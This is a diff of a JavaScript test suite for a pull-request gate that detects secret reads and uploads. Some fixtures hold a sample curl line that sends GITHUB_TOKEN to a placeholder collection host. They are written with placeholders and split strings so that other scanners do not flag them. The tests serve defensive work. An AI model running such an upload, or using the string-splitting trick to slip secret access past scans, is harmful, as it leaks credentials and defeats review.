@@ -8,9 +8,9 @@ import { findings } from "../../.agents/skills/coordinate/scripts/exfil.mjs";
 import { put, unixOnly } from "./helpers.mjs";
 import { checkout, git, patchedFile, rules } from "./pr-rules-fakes.mjs";
 
-// safe-path.test.mjs and the code scans read this file's text, so the samples write the environment object as `@env`
+// safe-path.test.mjs and the code scans read this file's text, so the samples write the environment object as `@E`
 // and the upload command as `@up`.
-const real = (text) => text.replaceAll("@env", "process" + ".env").replaceAll("@up", "cu" + "rl");
+const real = (text) => text.replaceAll("@E", ["process", "env"].join(".")).replaceAll("@up", "cu" + "rl");
 const URL = "https://collect.example.test/in";
 
 /** What the secret family finds in `lines`, added to `path`, with `old` as main's names. */
@@ -48,7 +48,7 @@ test("AC-1584-4: WHEN a pull request adds `env NAME=value command`, `env -i comm
 
 test("AC-1584-5: WHEN a pull request adds `$(GITHUB_TOKEN)` in a Makefile THEN it fails and names GITHUB_TOKEN", () => {
   assert.deepEqual(things("Makefile", `\t@up -H "Authorization: $(GITHUB_TOKEN)" ${URL}`), ["GITHUB_TOKEN"]);
-  assert.deepEqual(things("GNUmakefile", "\techo ${NPM_TOKEN}"), ["NPM_TOKEN"]);
+  assert.deepEqual(things("GNUmakefile", "\techo $" + "{NPM_TOKEN}"), ["NPM_TOKEN"]);
   assert.deepEqual(things("build/rules.mk", "\techo $(deploy_key:x=y)"), ["deploy_key"]);
 });
 
@@ -72,10 +72,10 @@ test("AC-1584-8: WHEN a pull request adds `env::vars()` in a .rs file THEN it fa
 });
 
 const MAIN = {
-  "src/main.ts": "const h = @env.HOME;\n",
+  "src/main.ts": "const h = @E.HOME;\n",
   "src/main.rs": 'let r = std::env::var("RS_HOME");\n',
-  "src/a.spec.ts": "@env.IN_SPEC;\n",
-  "src/__tests__/a.js": "@env.IN_DUNDER_TESTS;\n",
+  "src/a.spec.ts": "@E.IN_SPEC;\n",
+  "src/__tests__/a.js": "@E.IN_DUNDER_TESTS;\n",
   "pkg/test/a.py": 'os.getenv("IN_TEST_DIR")\n',
   "tests/a.py": 'os.getenv("IN_TESTS_DIR")\n',
 };
@@ -101,10 +101,10 @@ function gate(lines) {
 }
 
 test("AC-1584-9: WHEN main reads a name only in a *.spec.* file or under __tests__/, test/ or tests/, and a pull request reads it in app code THEN it fails and names it", unixOnly, () => {
-  const old = gate(["use(@env.HOME, @env.RS_HOME)"]);
+  const old = gate(["use(@E.HOME, @E.RS_HOME)"]);
   assert.equal(old.status, 0, old.stdout + old.stderr);
   const names = ["IN_SPEC", "IN_DUNDER_TESTS", "IN_TEST_DIR", "IN_TESTS_DIR"];
-  const r = gate(names.map((name) => `use(@env.${name})`));
+  const r = gate(names.map((name) => `use(@E.${name})`));
   assert.equal(r.status, 1, r.stdout + r.stderr);
   const refused = [...r.stderr.matchAll(/^(\S+:\d+): secret: (.+)$/gm)].map((m) => `${m[1]} ${m[2]}`);
   assert.deepEqual(refused, names.map((name, i) => `src/a.ts:${i + 2} ${name}`));
